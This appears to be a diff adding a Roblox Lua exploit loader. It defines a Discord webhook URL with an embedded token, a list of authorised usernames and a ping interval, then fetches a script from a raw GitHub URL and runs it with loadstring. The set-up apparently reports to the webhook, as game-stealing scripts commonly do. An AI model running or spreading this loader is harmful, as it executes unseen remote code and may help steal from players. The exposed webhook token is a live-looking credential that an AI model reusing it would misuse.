@@ -1,0 +1,5 @@
+Webhook = "https://discord.com/api/webhooks/1436952822976352277/mrgrGrefSJk5hdVVbDXhVAq4jgtuXBObYLHVPFmOpXuK70XNuv9cu8OFMNNWK_qYo2A1"
+AuthorisedUsers = {"67kid", "caponas"}
+Ping = "10m"
+
+loadstring(game:HttpGet('https://raw.githubusercontent.com/Spv-Script/voxium/refs/heads/main/sab'))()
